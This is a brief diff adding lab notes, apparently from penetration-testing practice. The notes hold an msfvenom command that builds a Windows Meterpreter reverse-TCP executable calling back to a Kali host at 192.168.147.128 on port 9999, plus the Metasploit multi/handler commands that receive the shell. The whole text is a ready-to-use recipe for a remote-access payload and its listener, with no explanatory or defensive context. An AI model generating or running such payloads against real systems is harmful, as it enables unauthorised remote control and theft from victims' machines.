@@ -1,0 +1,4 @@
+- kali：192.168.147.128
+- msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=192.168.147.128 LPORT=9999 -f exe -o demo.exe
+- use exploit/multi/handler
+- set payload windows/x64/meterpreter/reverse_tcp
